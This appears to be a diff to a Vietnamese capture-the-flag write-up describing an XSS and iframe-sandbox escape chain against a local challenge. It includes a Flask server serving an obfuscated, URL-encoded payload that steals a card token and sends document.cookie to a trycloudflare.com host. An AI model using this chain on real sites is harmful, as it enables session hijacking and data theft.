@@ -64,5 +64,32 @@ Exploit chains: XSS + Jail Escape + Cookie Theft
   + Để postMessage cần dùng window.open() để load trang mới -> cần thực thi được js
   + để khởi attack cần có điểm khởi đầu thực js -> tự host 1 file html set content-type: text/html để driver.get(url) truy cập và thực thi mã js
   + Tiếp theo để giải quyết các hạn chế trong /preview.html cần nghiên cứu các [giá trị thuộc tính sandbox của iframe](https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Elements/iframe)
-  + 
+  + chúng ta cần sử dụng 3 thuộc tính của sandbox là: allow-script(Cho phép trang web thực hiện các script), allow-popups(cho phép mở cửa sổ mới), allow-popups-to-escape-sandbox(mở một ngữ cảnh duyệt web mới mà không buộc áp dụng các biện pháp bảo mật cho tài liệu đó - nếu không cửa số mới sẽ thừa hưởng từ cha bao gồm của origin)
+  + tuy nhiên trong data truyền vào /preview.html có filter các từ nhạy cảm như: script, window, onload .v.v.v, chúng ta có thể sử dụng function [unescape](https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/unescape)(tuy nhiên hàm này chỉ có thể sử dụng ở trong các broswer, không có trong js truyền thống)
+  + Tiếp theo chỉ cần chút kiến thức về lập trình js để viết đoạn script truy cập từ /preview -> lấy token trong CARD_TOKEN trong trang đã load -> upload file trong /export -> truy cập vào /review để có cookie và kích hoạt file js đã upload -> đọc cookie về gửi về phía server
+## Exploit
+  + Mọi người có thể tham khảo setup server của tôi:
+```
+import flask
+app = flask.Flask(__name__)
+@app.route('/test.html')
+def index():
+    header = {'Content-Type': 'text/html'}
+    payload = (
+       '<!DOCTYPE html>'
+        '<html>'
+        '<body>'
+        '<iframe sandbox="allow-scripts allow-popups allow-popups-to-escape-sandbox" srcdoc="<!DOCTYPE html><html><body><script>var w = window.open(&quot;http://localhost:5000/preview&quot;);setTimeout(function(){w.postMessage(&quot;[][&apos;con&apos;+&apos;structor&apos;][&apos;con&apos;+&apos;structor&apos;](unescape(&apos;%66%65%74%63%68%28%27%68%74%74%70%3a%2f%2f%6c%6f%63%61%6c%68%6f%73%74%3a%35%30%30%30%2f%65%78%70%6f%72%74%27%2c%20%7b%6d%65%74%68%6f%64%3a%20%27%50%4f%53%54%27%2c%20%68%65%61%64%65%72%73%3a%20%7b%27%43%6f%6e%74%65%6e%74%2d%54%79%70%65%27%3a%20%27%61%70%70%6c%69%63%61%74%69%6f%6e%2f%6a%61%76%61%73%63%72%69%70%74%27%2c%20%27%58%2d%43%61%72%64%2d%54%6f%6b%65%6e%27%3a%20%43%41%52%44%5f%54%4f%4b%45%4e%7d%2c%20%62%6f%64%79%3a%20%27%66%65%74%63%68%28%5c%22%68%74%74%70%73%3a%2f%2f%72%61%6e%67%65%2d%66%6c%79%69%6e%67%2d%70%6f%6c%69%73%68%65%64%2d%63%68%61%69%6e%2e%74%72%79%63%6c%6f%75%64%66%6c%61%72%65%2e%63%6f%6d%2f%3f%66%6c%61%67%3d%5c%22%2b%64%6f%63%75%6d%65%6e%74%2e%63%6f%6f%6b%69%65%29%27%7d%29%2e%74%68%65%6e%28%72%20%3d%3e%20%72%2e%74%65%78%74%28%29%29%2e%74%68%65%6e%28%6e%61%6d%65%20%3d%3e%20%7b%77%69%6e%64%6f%77%2e%6c%6f%63%61%74%69%6f%6e%3d%27%68%74%74%70%3a%2f%2f%6c%6f%63%61%6c%68%6f%73%74%3a%35%30%30%30%2f%72%65%76%69%65%77%3f%77%69%64%67%65%74%3d%27%2b%6e%61%6d%65%7d%29%3b&apos;))()&quot;,&quot;*&quot;)},1000)</script></body></html>">'
+        '</iframe>'
+        '</body>'
+        '</html>'	
+    )
+    return flask.Response(payload, headers=header)
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=4444)
+```
+  + chạy đoạn python, dùng cloudflare tunnel/ngrok để tạo public ip
+  + gửi tới /report với url độc hại
+  + lấy flag
 
+    
